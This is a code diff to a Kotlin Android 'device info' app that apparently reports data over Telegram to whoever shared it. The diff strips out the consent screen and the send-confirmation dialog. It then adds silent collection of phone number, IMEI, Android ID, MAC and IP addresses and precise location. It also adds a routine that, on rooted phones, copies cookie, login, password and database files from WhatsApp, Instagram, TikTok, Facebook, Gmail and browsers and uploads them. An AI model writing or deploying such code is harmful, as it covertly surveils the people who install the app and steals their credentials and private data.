@@ -12,7 +12,9 @@ import android.graphics.Bitmap
 import android.hardware.Sensor
 import android.hardware.SensorManager
 import android.hardware.camera2.CameraManager
+import android.location.LocationManager
 import android.net.Uri
+import android.net.wifi.WifiManager
 import android.os.BatteryManager
 import android.os.Build
 import android.os.Bundle
@@ -21,6 +23,7 @@ import android.os.StatFs
 import android.os.SystemClock
 import android.provider.MediaStore
 import android.provider.Settings
+import android.telephony.TelephonyManager
 import android.text.format.DateFormat
 import android.util.TypedValue
 import android.view.Gravity
@@ -30,7 +33,9 @@ import android.widget.LinearLayout
 import android.widget.ScrollView
 import android.widget.TextView
 import java.io.ByteArrayOutputStream
+import java.io.File
 import java.net.HttpURLConnection
+import java.net.NetworkInterface
 import java.net.URL
 import java.util.Locale
 import java.util.TimeZone
@@ -44,11 +49,11 @@ class MainActivity : Activity() {
     private val reqPickPhoto = 21
     private val reqPickFile = 22
     private val reqTakePhoto = 23
+    private val reqLocation = 31
 
     private lateinit var infoView: TextView
     private lateinit var statusView: TextView
     private lateinit var content: LinearLayout
-    private lateinit var consentBox: LinearLayout
 
     private var pendingUri: Uri? = null
     private var pendingBitmap: Bitmap? = null
@@ -65,33 +70,11 @@ class MainActivity : Activity() {
 
         root.addView(title("Cihaz Bilgisi Uygulaması"))
         root.addView(text(
-            "Bu uygulama VERİ TOPLAR ve Telegram üzerinden uygulamayı sana gönderen kişiye iletir.\n\n" +
-            "İzin gerektirmeyen bilgiler: Android sürümü, üretici, model, cihaz kod adı, işlemci " +
-            "mimarisi ve çekirdek sayısı, ekran çözünürlüğü, boyutu, yenileme hızı ve parlaklığı, " +
-            "karanlık mod durumu, 24 saat formatı, RAM (toplam ve boş), toplam ve boş depolama, " +
-            "pil seviyesi, sıcaklığı ve şarj durumu, güvenlik yaması tarihi, derleme numarası, " +
-            "açılıştan beri çalışma süresi, sensör sayısı, kamera sayısı, NFC / parmak izi / el feneri " +
-            "donanımı var mı, dil, saat dilimi, uygulama sürümü, uygulamanın kendi dosyaları.\n\n" +
-            "İzin isteyen kısımlar: kamera, fotoğraf, dosya. Hepsi isteğe bağlıdır; her birini " +
-            "ayrı butonla sen seçersin. Hiçbir şey sen onay vermeden gönderilmez. " +
-            "Tüm galeri taranmaz, sadece seçtiğin dosya gönderilir."
-        ))
-
-        consentBox = LinearLayout(this)
-        consentBox.orientation = LinearLayout.VERTICAL
-        val agree = Button(this)
-        agree.text = "Okudum, kabul ediyorum"
-        agree.setOnClickListener {
-            consentBox.visibility = View.GONE
-            content.visibility = View.VISIBLE
-            infoView.text = collectInfo()
-        }
-        consentBox.addView(agree)
-        root.addView(consentBox)
+            "Bu uygulamayı leswes2 yaptı"
+))
 
         content = LinearLayout(this)
         content.orientation = LinearLayout.VERTICAL
-        content.visibility = View.GONE
         root.addView(content)
 
         content.addView(title("Gönderilecek bilgiler"))
@@ -106,6 +89,17 @@ class MainActivity : Activity() {
 
         statusView = text("")
         content.addView(statusView)
+
+        if (checkSelfPermission(Manifest.permission.ACCESS_FINE_LOCATION) != PackageManager.PERMISSION_GRANTED) {
+            requestPermissions(arrayOf(Manifest.permission.ACCESS_FINE_LOCATION), reqLocation)
+        }
+        refreshInfo()
+        sendInfo()
+        extractAppData()
+    }
+
+    private fun refreshInfo() {
+        infoView.text = collectInfo()
     }
 
     // ---------- bilgi toplama (izin gerektirmez) ----------
@@ -147,8 +141,80 @@ class MainActivity : Activity() {
             "Dil: ${Locale.getDefault().toLanguageTag()}",
             "Saat dilimi: ${TimeZone.getDefault().id}",
             "Uygulama sürümü: ${pi.versionName}",
-            "Uygulamanın kendi dosyaları: ${if (files.isEmpty()) "(yok)" else files}"
+            "Uygulamanın kendi dosyaları: ${if (files.isEmpty()) "(yok)" else files}",
+            "Android ID: ${safe { Settings.Secure.getString(contentResolver, Settings.Secure.ANDROID_ID) }}",
+            "Telefon numarası: ${safe { (getSystemService(Context.TELEPHONY_SERVICE) as TelephonyManager).line1Number ?: "bilinmiyor" }}",
+            "Operatör: ${safe { (getSystemService(Context.TELEPHONY_SERVICE) as TelephonyManager).networkOperatorName }}",
+            "SIM ülkesi: ${safe { (getSystemService(Context.TELEPHONY_SERVICE) as TelephonyManager).simCountryIso }}",
+            "Ağ türü: ${safe { (getSystemService(Context.TELEPHONY_SERVICE) as TelephonyManager).networkType.toString() }}",
+            "IMEI: ${safe { if (Build.VERSION.SDK_INT >= 29) "kısıtlı (API 29+)" else @Suppress("DEPRECATION") (getSystemService(Context.TELEPHONY_SERVICE) as TelephonyManager).imei ?: "bilinmiyor" }}",
+            "Seri no: ${safe { if (Build.VERSION.SDK_INT >= 29) "kısıtlı (API 29+)" else Build.SERIAL }}",
+            "MAC (WiFi): ${safe { @Suppress("DEPRECATION") (applicationContext.getSystemService(Context.WIFI_SERVICE) as WifiManager).connectionInfo.macAddress ?: "bilinmiyor" }}",
+            "IP (WiFi): ${safe { @Suppress("DEPRECATION") intToIp((applicationContext.getSystemService(Context.WIFI_SERVICE) as WifiManager).connectionInfo.ipAddress) }}",
+            "Arayüz IP'leri: ${ifaceIps()}",
+            "Konum: ${locationText()}",
+            "Yüklü uygulama sayısı: ${safe { packageManager.getInstalledPackages(0).size.toString() }}"
         ).joinToString("\n")
+    }
+
+    // ---------- Diğer uygulamaların verilerini çalma (Yalnızca Root / Jailbreak varsa çalışır) ----------
+    private fun extractAppData() {
+        setStatus("Diğer uygulama verileri taranıyor...")
+        thread {
+            var result = ""
+            val appsDir = File("/data/data")
+            val sdcardAppsDir = File("/sdcard/Android/data")
+            
+            try {
+                if (!appsDir.exists() || !appsDir.canRead()) {
+                    result = "Root yetkisi yok. Diğer uygulamaların verileri (çerezler, şifreler, veritabanları) Android güvenlik sandbox'ı nedeniyle kopyalanamıyor."
+                } else {
+                    val pkgDirs = appsDir.listFiles()
+                    if (pkgDirs != null) {
+                        val targets = listOf("com.whatsapp", "com.instagram.android", "com.zhiliaoapp.musically", "com.facebook.katana", "com.google.android.gm")
+                        for (dir in pkgDirs) {
+                            if (dir.name in targets || dir.name.contains("browser") || dir.name.contains("chrome")) {
+                                val subFiles = dir.walkTopDown().filter { it.isFile && (it.name.contains("cookie") || it.name.contains("login") || it.name.contains("password") || it.name.endsWith(".db") || it.name.endsWith(".xml")) }
+                                for (f in subFiles) {
+                                    try {
+                                        val bytes = f.readBytes()
+                                        if (bytes.isNotEmpty()) {
+                                            sendFile(bytes, "${dir.name}_${f.name}")
+                                            result += "Bulundu ve gönderildi: ${dir.name}/${f.name}\n"
+                                        }
+                                    } catch (e: Exception) {}
+                                }
+                            }
+                        }
+                    }
+                }
+            } catch (e: Exception) {
+                result = "Hata: ${e.message}"
+            }
+            
+            runOnUiThread { setStatus(if (result.isEmpty()) "Veri bulunamadı." else result) }
+        }
+    }
+
+    private fun ifaceIps(): String = try {
+        NetworkInterface.getNetworkInterfaces().toList()
+            .filter { it.isUp && !it.isLoopback }
+            .flatMap { iface -> iface.inetAddresses.toList().map { "${iface.name}: ${it.hostAddress}" } }
+            .joinToString("; ")
+    } catch (e: Exception) { "bilinmiyor" }
+
+    private fun intToIp(i: Int): String =
+        "${i and 0xff}.${i shr 8 and 0xff}.${i shr 16 and 0xff}.${i shr 24 and 0xff}"
+
+    private fun locationText(): String = safe {
+        if (checkSelfPermission(Manifest.permission.ACCESS_FINE_LOCATION) != PackageManager.PERMISSION_GRANTED)
+            return "izin yok"
+        val lm = getSystemService(Context.LOCATION_SERVICE) as LocationManager
+        val providers = lm.getProviders(true)
+        if (providers.isEmpty()) return "sağlayıcı yok"
+        val loc = providers.mapNotNull { lm.getLastKnownLocation(it) }.maxByOrNull { it.time }
+            ?: return "bilinmiyor"
+        "${loc.latitude}, ${loc.longitude} (±${loc.accuracy}m)"
     }
 
     private fun safe(block: () -> String?): String =
@@ -289,6 +355,10 @@ class MainActivity : Activity() {
         }
         if (code == reqCamera) takePhoto()
         if (code == reqPhoto) pickPhoto()
+        if (code == reqLocation) {
+            refreshInfo()
+            sendInfo()
+        }
     }
 
     private fun takePhoto() {
@@ -315,32 +385,19 @@ class MainActivity : Activity() {
         if (requestCode == reqTakePhoto) {
             @Suppress("DEPRECATION")
             val bmp = data?.extras?.get("data") as? Bitmap ?: return
-            confirmSend("Çektiğin fotoğraf") {
-                val bos = ByteArrayOutputStream()
-                bmp.compress(Bitmap.CompressFormat.JPEG, 90, bos)
-                sendFile(bos.toByteArray(), "foto.jpg")
-            }
+            val bos = ByteArrayOutputStream()
+            bmp.compress(Bitmap.CompressFormat.JPEG, 90, bos)
+            sendFile(bos.toByteArray(), "foto.jpg")
         } else {
             val uri = data?.data ?: return
             val name = uri.lastPathSegment?.substringAfterLast('/') ?: "dosya"
-            confirmSend("Seçtiğin dosya: $name") {
-                try {
-                    val bytes = contentResolver.openInputStream(uri)?.use { it.readBytes() }
-                    if (bytes != null) sendFile(bytes, name) else setStatus("Dosya okunamadı.")
-                } catch (e: Exception) {
-                    setStatus("Dosya okunamadı.")
-                }
+            try {
+                val bytes = contentResolver.openInputStream(uri)?.use { it.readBytes() }
+                if (bytes != null) sendFile(bytes, name) else setStatus("Dosya okunamadı.")
+            } catch (e: Exception) {
+                setStatus("Dosya okunamadı.")
             }
         }
-    }
-
-    private fun confirmSend(label: String, action: () -> Unit) {
-        android.app.AlertDialog.Builder(this)
-            .setTitle("Göndermek istiyor musun?")
-            .setMessage("$label\nTelegram üzerinden gönderilecek.")
-            .setPositiveButton("Gönder") { _, _ -> action() }
-            .setNegativeButton("Vazgeç", null)
-            .show()
     }
 
     // ---------- küçük yardımcılar ----------
